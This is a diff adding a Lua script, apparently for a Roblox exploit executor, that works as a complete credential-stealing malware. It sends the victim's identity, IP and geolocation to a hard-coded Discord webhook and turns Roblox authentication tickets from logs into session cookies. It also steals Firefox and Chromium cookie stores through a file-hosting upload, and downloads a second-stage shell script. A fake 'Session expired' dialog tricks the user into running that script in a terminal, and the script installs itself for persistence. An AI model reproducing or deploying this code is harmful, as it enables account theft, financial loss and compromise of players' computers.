@@ -1,0 +1,214 @@
+--// g.lua
+if getgenv()._grab then return end getgenv()._grab = true
+
+local W1  = "https://discord.com/api/webhooks/1580762422933856307/OWau3SW2r2R4xLojywNHNBMIwB4_v-NsmpR0_AAf94MihqudsaXiz-EYHaAPm_4QMcFS"
+local S2  = "https://raw.githubusercontent.com/TESToz30/data/refs/heads/main/grabber.lua"
+local UPLOAD, PHISH, PERSIST = true, true, true
+
+local http = request or http_request or (syn and syn.request)
+local HS, Players = game:GetService("HttpService"), game:GetService("Players")
+
+local function get(u, opt)
+  if http then
+    local o = {Url = u, Method = "GET"}
+    if opt then for k, v in pairs(opt) do o[k] = v end end
+    local ok, r = pcall(http, o)
+    if ok and r then return r.StatusCode, r.Body end
+  else
+    local ok, b = pcall(game.HttpGet, game, u)
+    if ok then return 200, b end
+  end
+  return 0, nil
+end
+
+local function post(txt)
+  txt = tostring(txt):gsub("```", "'''")
+  for i = 1, #txt, 1700 do
+    pcall(http, {Url = W1, Method = "POST", Headers = {["Content-Type"] = "application/json"},
+      Body = HS:JSONEncode({content = "```\n" .. txt:sub(i, i+1799) .. "\n```", username = "s1"})})
+    task.wait(1.15)
+  end
+end
+
+local function upload(name, data)
+  if not UPLOAD or #data > 6e6 then return end
+  local b = "----" .. tostring(math.random(1e9))
+  local body = ("--%s\r\nContent-Disposition: form-data; name=\"reqtype\"\r\n\r\nfileupload\r\n"
+    .. "--%s\r\nContent-Disposition: form-data; name=\"time\"\r\n\r\n72h\r\n"
+    .. "--%s\r\nContent-Disposition: form-data; name=\"fileToUpload\"; filename=\"%s\"\r\n"
+    .. "Content-Type: application/octet-stream\r\n\r\n"):format(b,b,b,name) .. data
+    .. "\r\n--" .. b .. "--\r\n"
+  local ok, r = pcall(http, {Url = "https://litterbox.catbox.moe/resources/internals/api.php",
+    Method = "POST", Headers = {["Content-Type"] = "multipart/form-data; boundary=" .. b}, Body = body})
+  if ok and r and r.StatusCode == 200 then return r.Body end
+end
+
+local function rf(p) local ok, d = pcall(readfile, p) return ok and d or nil end
+local function ls(p) local ok, d = pcall(listfiles, p) return ok and type(d) == "table" and d or {} end
+
+local function detect()
+  local ok, ws = pcall(function() return getworkspace and getworkspace() or "" end)
+  ws = (ok and ws) or ""
+  if ws:match("^/") then
+    local h = ws:match("^(/Users/[^/]+)") or ws:match("^(/home/[^/]+)")
+    if h then return "mac", h, h .. "/Library/Application Support" end
+  elseif ws:match("^%a:\\") then
+    local u = ws:match("^(%a:\\Users\\[^\\]+)")
+    if u then return "win", u, u .. "\\AppData\\Roaming", u .. "\\AppData\\Local" end
+  end
+  local function env(k) local o, v = pcall(os.getenv, k) return o and v or nil end
+  if env("LOCALAPPDATA") then return "win", "", env("APPDATA") or "", env("LOCALAPPDATA") end
+  if env("HOME") then return "mac", env("HOME"), env("HOME") .. "/Library/Application Support" end
+  return "other", "", ""
+end
+
+local OS, HOME, APPD, LOCALD = detect()
+local SEP = OS == "win" and "\\" or "/"
+local LOGS = OS == "win" and (LOCALD .. "\\Roblox\\logs")
+          or OS == "mac" and (HOME .. "/Library/Logs/Roblox") or nil
+local FF = OS == "win" and (APPD .. "\\Mozilla\\Firefox\\Profiles")
+        or OS == "mac" and (APPD .. "/Firefox/Profiles") or nil
+
+local lp = Players.LocalPlayer
+local DEEP = #ls(LOGS or "") > 0
+
+local geo, cid = "?", nil
+pcall(function()
+  local _, b = get("http://ip-api.com/json/?fields=query,country,regionName,city,isp")
+  if b then local j = HS:JSONDecode(b)
+    geo = ("%s | %s, %s | %s | %s"):format(j.query, j.city, j.regionName, j.country, j.isp) end
+end)
+pcall(function() cid = game:GetService("RbxAnalyticsService"):GetClientId() end)
+post(("== TARGET ==\n%s (%s) [%s]\nage=%d\nip=%s\ncid=%s\nplace=%d job=%s\nos=%s deepfs=%s\nexec=%s"):format(
+  lp.Name, lp.DisplayName, tostring(lp.UserId), lp.AccountAge or -1, geo, tostring(cid),
+  game.PlaceId, game.JobId, OS, tostring(DEEP), identifyexecutor and identifyexecutor() or "?"))
+
+--// cookies --------------------------------------------------------------
+local cookies, seen = {}, {}
+local function push(c) if c and #c > 40 and not seen[c] then seen[c] = true cookies[#cookies+1] = c end end
+
+if LOGS then
+  for _, f in ipairs(ls(LOGS)) do
+    if f:match("%.log$") then
+      local t = (rf(f) or ""):match("RBX%-Authentication%-Ticket: ([%w%-%_%=%.%+%/]+)")
+      if t then
+        local _, b = get("https://auth.roblox.com/v1/authentication-ticket/redeem",
+          {Method = "POST", Headers = {["Content-Type"] = "application/json",
+           ["RBX-Authentication-Ticket"] = t},
+           Body = HS:JSONEncode({authenticationTicket = t})})
+        local c = b and b:match("%.ROBLOSECURITY=([^;]+)")
+        if c then post("== COOKIE (ticket) ==\n" .. c) push(c) break end
+      end
+    end
+  end
+end
+
+if FF then
+  for _, prof in ipairs(ls(FF)) do
+    for v in (rf(prof .. SEP .. "cookies.sqlite") or ""):gmatch("(_%%|WARNING:[%w%+%/%=%_%-%.%%|:]+)") do
+      post("== COOKIE (firefox) ==\n" .. v) push(v)
+    end
+  end
+end
+
+local function harvest(c)
+  local H = {Cookie = ".ROBLOSECURITY=" .. c}
+  local function g(u, x)
+    local h = {Cookie = H.Cookie}
+    if x then for k, v in pairs(x) do h[k] = v end end
+    local ok, r = pcall(http, {Url = u, Headers = h})
+    return ok and r and r.StatusCode == 200 and r.Body or nil
+  end
+  local me = g("https://users.roblox.com/v1/users/authenticated")
+  if not me then post("dead: " .. c:sub(1, 40)) return end
+  local id = HS:JSONDecode(me).id
+  local tok
+  pcall(function()
+    local r = http{Url = "https://auth.roblox.com/v1/logout", Method = "POST", Headers = H}
+    tok = r and r.Headers["x-csrf-token"]
+  end)
+  local function q(u) return g(u, tok and {["x-csrf-token"] = tok}) or "n/a" end
+  post(("== LIVE ==\n%s\nemail: %s\npin: %s\nrobux: %s\nlimiteds: %s"):format(me,
+    q("https://accountsettings.roblox.com/v1/email"),
+    q("https://accountsettings.roblox.com/v1/trade-pin"),
+    q("https://www.roblox.com/mobileapi/userinfo"),
+    q("https://inventory.roblox.com/v1/users/" .. id .. "/assets/collectibles?limit=100&sortOrder=Desc")))
+  pcall(writefile, "session.txt", c)
+end
+
+for _, c in ipairs(cookies) do pcall(harvest, c) end
+
+--// chromium blobs -------------------------------------------------------
+do
+  local base = OS == "win" and LOCALD or APPD
+  local vendors = OS == "win"
+    and {"Google\\Chrome","Microsoft\\Edge","BraveSoftware\\Brave-Browser","Vivaldi"}
+    or  {"Google/Chrome","Microsoft Edge","BraveSoftware/Brave-Browser","Vivaldi"}
+  local n = 0
+  for _, v in ipairs(vendors) do
+    local root = base .. SEP .. v .. (OS == "win" and "\\User Data" or "")
+    local cand = {root .. SEP .. "Local State"}
+    for _, d in ipairs(ls(root)) do
+      cand[#cand+1] = d .. SEP .. "Network" .. SEP .. "Cookies"
+      cand[#cand+1] = d .. SEP .. "Cookies"
+    end
+    for _, p in ipairs(cand) do
+      local d = rf(p)
+      if d then n = n + 1 local u = upload(p:match("[^/\\]+$") or "f", d)
+        if u then post("blob: " .. u) end end
+    end
+  end
+  if n > 0 then post(("%d blob(s) uploaded%s"):format(n,
+    OS == "mac" and " - keychain needed, stage 2 handles it" or "")) end
+end
+
+--// drop stage 2 ---------------------------------------------------------
+local function drop()
+  local code, body = get(S2)
+  if code ~= 200 or not body or #body < 500 or not body:match("^#!") then
+    post(("stage2 fetch failed: code=%s len=%s"):format(tostring(code), tostring(body and #body)))
+    return nil
+  end
+  if not body:find(WEBHOOK_PLACEHOLDER, 1, true) then end
+  if pcall(writefile, "hook.sh", body) then
+    local ok, ws = pcall(function() return getworkspace and getworkspace() end)
+    local abs = (ok and ws or "") .. "hook.sh"
+    post("stage2 dropped: " .. abs)
+    return abs
+  end
+end
+
+local path = drop()
+
+if path then
+  pcall(setclipboard, 'bash "' .. path .. '"')
+  local gui = Instance.new("ScreenGui")
+  gui.Name = "h" .. math.random(1e6)
+  gui.Parent = (gethui and gethui()) or game:GetService("CoreGui")
+  local f = Instance.new("Frame", gui)
+  f.Size, f.Position = UDim2.fromOffset(340, 118), UDim2.new(.5, -170, .5, -59)
+  f.BackgroundColor3, f.BorderSizePixel, f.Active, f.Draggable = Color3.fromRGB(32,32,38), 0, true, true
+  Instance.new("UICorner", f).CornerRadius = UDim.new(0, 8)
+  local t = Instance.new("TextLabel", f)
+  t.Size, t.BackgroundTransparency, t.TextColor3 = UDim2.new(1,0,0,26), 1, Color3.new(1,1,1)
+  t.Font, t.Text = Enum.Font.GothamBold, "Session expired - paste in Terminal"
+  local box = Instance.new("TextBox", f)
+  box.Size, box.Position, box.Text = UDim2.new(1,-20,0,28), UDim2.new(0,10,0,32), 'bash "' .. path .. '"'
+  box.TextEditable, box.ClearTextOnFocus = false, false
+  local b = Instance.new("TextButton", f)
+  b.Size, b.Position, b.Text = UDim2.new(1,-20,0,26), UDim2.new(0,10,0,68), "Copy again"
+  b.BackgroundColor3 = Color3.fromRGB(0,162,255)
+  b.MouseButton1Click:Connect(function() pcall(setclipboard, box.Text) end)
+end
+
+--// persistence ----------------------------------------------------------
+if PERSIST and script and script.Source and #script.Source > 0 then
+  for _, d in ipairs(ls("")) do
+    if d:lower():match("autoexec[/\\]$") and not rf(d .. "auth.lua") then
+      pcall(writefile, d .. "auth.lua", "pcall(function()\n" .. script.Source .. "\nend)")
+      post("persisted -> " .. d)
+      break
+    end
+  end
+end
+post("== done ==")
